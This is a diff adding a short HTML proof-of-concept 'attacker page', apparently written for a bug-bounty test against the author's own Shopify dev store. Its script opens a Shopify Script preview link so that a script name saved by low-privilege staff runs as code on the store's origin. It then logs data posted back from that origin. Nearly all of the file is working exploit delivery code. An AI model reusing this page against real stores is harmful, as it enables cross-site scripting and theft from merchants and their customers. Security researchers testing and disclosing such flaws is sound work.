@@ -1,0 +1,17 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>PoC 3659: attacker page</title>
+<h3>Attacker's page (security test, own dev store xenoids-sh4-a only)</h3>
+<p>One click opens a Shopify Script preview link. The script's NAME, saved by staff without theme rights, runs as code on the store's address. Fragment: the value of preview_script_id from the link.</p>
+<button id="go" style="font-size:20px;padding:12px">Visit the store</button>
+<pre id="log" style="white-space:pre-wrap;font-size:16px;line-height:1.5"></pre>
+<script>
+const O = 'https://xenoids-sh4-a.myshopify.com';
+const log = s => document.getElementById('log').textContent += s + '\n';
+addEventListener('message', e => { if (e.origin === O && e.data && e.data.zq) log('from ' + new URL(e.origin).host + ': ' + e.data.zq); });
+document.getElementById('go').onclick = () => {
+  window.open(O + '/services/script_previews/recalculate?preview_script_id=' + location.hash.slice(1) + '&return_to=%2F');
+  log('store window opened');
+};
+</script>
